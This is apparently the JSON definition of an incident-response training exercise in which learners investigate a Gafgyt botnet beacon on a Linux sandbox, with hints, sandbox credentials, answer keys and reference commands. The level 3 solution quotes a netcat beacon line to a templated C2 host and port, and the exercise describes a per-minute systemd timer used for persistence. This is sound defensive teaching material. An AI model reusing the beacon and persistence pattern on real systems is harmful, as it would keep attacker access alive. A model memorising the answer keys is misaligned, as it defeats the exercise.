@@ -1,0 +1,271 @@
+{
+  "title": "2026-11-30_Gafgyt_Botnet_Investigation_8da",
+  "description": "You are an incident responder tasked with investigating a suspected Gafgyt (BASHLITE) botnet infection on a Linux-based system. Your goal is to identify and analyze the malicious activities, including command-and-control (C2) communication, persistence mechanisms, and any unauthorized data collection or network attacks.",
+  "prerequisites": [
+    "Basic knowledge of Unix/Linux",
+    "Basic networking knowledge"
+  ],
+  "outcomes": [
+    "Enumerate and analyze running services to identify suspicious activities.",
+    "Investigate systemd services and timers to uncover persistence mechanisms.",
+    "Analyze network communication to identify C2 beacons and unauthorized network attacks."
+  ],
+  "state": "UNRELEASED",
+  "show_stepper_bar": true,
+  "levels": [
+    {
+      "title": "Introduction",
+      "level_type": "INFO_LEVEL",
+      "order": 0,
+      "estimated_duration": 0,
+      "minimal_possible_solve_time": null,
+      "content": "You are an incident responder tasked with investigating a suspected Gafgyt (BASHLITE) botnet infection on a Linux-based system. Your goal is to identify and analyze the malicious activities, including command-and-control (C2) communication, persistence mechanisms, and any unauthorized data collection or network attacks."
+    },
+    {
+      "title": "Get Access",
+      "level_type": "ACCESS_LEVEL",
+      "order": 1,
+      "estimated_duration": 0,
+      "minimal_possible_solve_time": null,
+      "passkey": "start",
+      "cloud_content": "To access the sandbox environment, use the following credentials:\n\nHostname: bot1\nUsername: cyrano\nPassword: cyrano\n\nType 'start' to proceed to the next level.",
+      "local_content": "To access the sandbox environment, use the following credentials:\n\nHostname: bot1\nUsername: cyrano\nPassword: cyrano\n\nType 'start' to proceed to the next level."
+    },
+    {
+      "title": "Identify the C2 Beacon Service",
+      "level_type": "TRAINING_LEVEL",
+      "order": 2,
+      "estimated_duration": 10,
+      "minimal_possible_solve_time": null,
+      "answer": "bot-beacon.service",
+      "answer_variable_name": null,
+      "content": "Security monitoring has detected an unusual network-facing component on the compromised host. Investigate the running services and identify the service responsible for sending beacon periodically to the C2 Server.",
+      "solution": "1. List all systemd services:\n```bash\nsystemctl list-units --type=service --all\n```\nThis command will display all systemd services, including inactive ones.\n\n2. Identify suspicious services:\nLook for services with unusual names or descriptions. Pay attention to services that might be related to network communication or system health monitoring.\n\n3. Check the status of suspicious services:\n```bash\nsystemctl status <service_name>\n```\nReplace `<service_name>` with the name of the suspicious service identified in the previous step. This command will provide detailed information about the service, including its execution path and recent logs.\n\n4. Inspect the service unit file:\n```bash\nsystemctl cat <service_name>\n```\nThis command will display the contents of the service unit file, which includes the `ExecStart` directive specifying the path of the script launched by the service.\n\n5. Analyze the script:\n```bash\ncat /usr/local/lib/.botcache/beacon.sh\n```\nThis script is responsible for sending beacon messages to the C2 server. The hidden flag is the name of the service responsible for this activity.",
+      "solution_penalized": false,
+      "hints": [
+        {
+          "title": "First hint title",
+          "content": "Use `systemctl list-units --type=service --all` to list all systemd services.",
+          "hint_penalty": 0,
+          "order": 0
+        },
+        {
+          "title": "Second hint title",
+          "content": "Look for services with unusual names or descriptions related to network communication or system health monitoring.",
+          "hint_penalty": 1,
+          "order": 1
+        },
+        {
+          "title": "Third hint title",
+          "content": "Use `systemctl status <service_name>` to check the status of suspicious services and identify the service responsible for beaconing.",
+          "hint_penalty": 2,
+          "order": 2
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 10,
+      "variant_answers": false,
+      "reference_solution": [
+        {
+          "state_name": "identify_beacon_service",
+          "prereq_state": [],
+          "cmd": "systemctl list-units --type=service --all",
+          "cmd_type": "bash-command",
+          "cmd_regex": "systemctl list-units --type=service --all",
+          "optional": false
+        },
+        {
+          "state_name": "check_service_status",
+          "prereq_state": [
+            "identify_beacon_service"
+          ],
+          "cmd": "systemctl status bot-beacon.service",
+          "cmd_type": "bash-command",
+          "cmd_regex": "systemctl status bot-beacon.service",
+          "optional": false
+        },
+        {
+          "state_name": "inspect_service_unit_file",
+          "prereq_state": [
+            "check_service_status"
+          ],
+          "cmd": "systemctl cat bot-beacon.service",
+          "cmd_type": "bash-command",
+          "cmd_regex": "systemctl cat bot-beacon.service",
+          "optional": false
+        },
+        {
+          "state_name": "analyze_script",
+          "prereq_state": [
+            "inspect_service_unit_file"
+          ],
+          "cmd": "cat /usr/local/lib/.botcache/beacon.sh",
+          "cmd_type": "bash-command",
+          "cmd_regex": "cat /usr/local/lib/.botcache/beacon.sh",
+          "optional": false
+        }
+      ],
+      "expected_commands": [],
+      "commands_required": false
+    },
+    {
+      "title": "Determine the C2 Port",
+      "level_type": "TRAINING_LEVEL",
+      "order": 3,
+      "estimated_duration": 10,
+      "minimal_possible_solve_time": null,
+      "answer": "2222",
+      "answer_variable_name": null,
+      "content": "An unfamiliar network service appears to be involved in unauthorized communication with an external system. Investigate the service and determine the network port associated with this communication.",
+      "solution": "1. Identify the suspicious service:\nFrom the previous task, you identified the service `bot-beacon.service` as responsible for sending beacon messages to the C2 server.\n\n2. Inspect the service unit file:\n```bash\nsystemctl cat bot-beacon.service\n```\nThis command will display the contents of the service unit file, which includes the `ExecStart` directive specifying the path of the script launched by the service.\n\n3. Analyze the script:\n```bash\ncat /usr/local/lib/.botcache/beacon.sh\n```\nThis script is responsible for sending beacon messages to the C2 server. The script contains the following line:\n```bash\nnc -w 5 {{ c2_host | quote }} {{ c2_port | int }} 2>/dev/null || true\n```\nThe `c2_port` variable specifies the network port used for communication with the C2 server.\n\n4. Determine the C2 port:\nThe `c2_port` variable is set to `2222` in the script. This is the network port associated with the unauthorized communication.",
+      "solution_penalized": false,
+      "hints": [
+        {
+          "title": "First hint title",
+          "content": "Use `systemctl cat bot-beacon.service` to inspect the service unit file.",
+          "hint_penalty": 0,
+          "order": 0
+        },
+        {
+          "title": "Second hint title",
+          "content": "Analyze the script `/usr/local/lib/.botcache/beacon.sh` to identify the network port used for communication with the C2 server.",
+          "hint_penalty": 1,
+          "order": 1
+        },
+        {
+          "title": "Third hint title",
+          "content": "Look for the `nc` command in the script and identify the port number specified in the command.",
+          "hint_penalty": 2,
+          "order": 2
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 10,
+      "variant_answers": false,
+      "reference_solution": [
+        {
+          "state_name": "identify_suspicious_service",
+          "prereq_state": [],
+          "cmd": "systemctl list-units --type=service --all",
+          "cmd_type": "bash-command",
+          "cmd_regex": "systemctl list-units --type=service --all",
+          "optional": false
+        },
+        {
+          "state_name": "inspect_service_unit_file",
+          "prereq_state": [
+            "identify_suspicious_service"
+          ],
+          "cmd": "systemctl cat bot-beacon.service",
+          "cmd_type": "bash-command",
+          "cmd_regex": "systemctl cat bot-beacon.service",
+          "optional": false
+        },
+        {
+          "state_name": "analyze_script",
+          "prereq_state": [
+            "inspect_service_unit_file"
+          ],
+          "cmd": "cat /usr/local/lib/.botcache/beacon.sh",
+          "cmd_type": "bash-command",
+          "cmd_regex": "cat /usr/local/lib/.botcache/beacon.sh",
+          "optional": false
+        },
+        {
+          "state_name": "determine_c2_port",
+          "prereq_state": [
+            "analyze_script"
+          ],
+          "cmd": "grep 'nc -w 5' /usr/local/lib/.botcache/beacon.sh",
+          "cmd_type": "bash-command",
+          "cmd_regex": "grep 'nc -w 5' /usr/local/lib/.botcache/beacon.sh",
+          "optional": false
+        }
+      ],
+      "expected_commands": [],
+      "commands_required": false
+    },
+    {
+      "title": "Identify the Persistence Timer",
+      "level_type": "TRAINING_LEVEL",
+      "order": 4,
+      "estimated_duration": 10,
+      "minimal_possible_solve_time": null,
+      "answer": "bot-beacon.timer",
+      "answer_variable_name": null,
+      "content": "Investigators suspect that the C2 beacon service automatically resumes after the system starts and continues to execute periodically. Determine which system component is responsible for scheduling this activity.",
+      "solution": "1. List all systemd timers:\n```bash\nsystemctl list-timers --all\n```\nThis command will display all systemd timers, including inactive ones.\n\n2. Identify the timer associated with the suspicious service:\nLook for timers with names related to the `bot-beacon.service`. The timer name will typically be similar to the service name but with a `.timer` suffix.\n\n3. Inspect the timer unit file:\n```bash\nsystemctl cat bot-beacon.timer\n```\nThis command will display the contents of the timer unit file, which includes the `OnCalendar` directive specifying the schedule for the timer.\n\n4. Analyze the timer schedule:\nThe `OnCalendar` directive in the timer unit file specifies the schedule for the timer. In this case, the schedule is `*:0/1`, which means the timer will trigger every minute.",
+      "solution_penalized": false,
+      "hints": [
+        {
+          "title": "First hint title",
+          "content": "Use `systemctl list-timers --all` to list all systemd timers.",
+          "hint_penalty": 0,
+          "order": 0
+        },
+        {
+          "title": "Second hint title",
+          "content": "Look for timers with names related to the `bot-beacon.service`.",
+          "hint_penalty": 1,
+          "order": 1
+        },
+        {
+          "title": "Third hint title",
+          "content": "Use `systemctl cat bot-beacon.timer` to inspect the timer unit file and identify the schedule for the timer.",
+          "hint_penalty": 2,
+          "order": 2
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 10,
+      "variant_answers": false,
+      "reference_solution": [
+        {
+          "state_name": "list_systemd_timers",
+          "prereq_state": [],
+          "cmd": "systemctl list-timers --all",
+          "cmd_type": "bash-command",
+          "cmd_regex": "systemctl list-timers --all",
+          "optional": false
+        },
+        {
+          "state_name": "identify_timer",
+          "prereq_state": [
+            "list_systemd_timers"
+          ],
+          "cmd": "systemctl list-timers --all | grep bot-beacon",
+          "cmd_type": "bash-command",
+          "cmd_regex": "systemctl list-timers --all | grep bot-beacon",
+          "optional": false
+        },
+        {
+          "state_name": "inspect_timer_unit_file",
+          "prereq_state": [
+            "identify_timer"
+          ],
+          "cmd": "systemctl cat bot-beacon.timer",
+          "cmd_type": "bash-command",
+          "cmd_regex": "systemctl cat bot-beacon.timer",
+          "optional": false
+        },
+        {
+          "state_name": "analyze_timer_schedule",
+          "prereq_state": [
+            "inspect_timer_unit_file"
+          ],
+          "cmd": "grep 'OnCalendar' /etc/systemd/system/bot-beacon.timer",
+          "cmd_type": "bash-command",
+          "cmd_regex": "grep 'OnCalendar' /etc/systemd/system/bot-beacon.timer",
+          "optional": false
+        }
+      ],
+      "expected_commands": [],
+      "commands_required": false
+    }
+  ],
+  "estimated_duration": 30,
+  "variant_sandboxes": false
+}
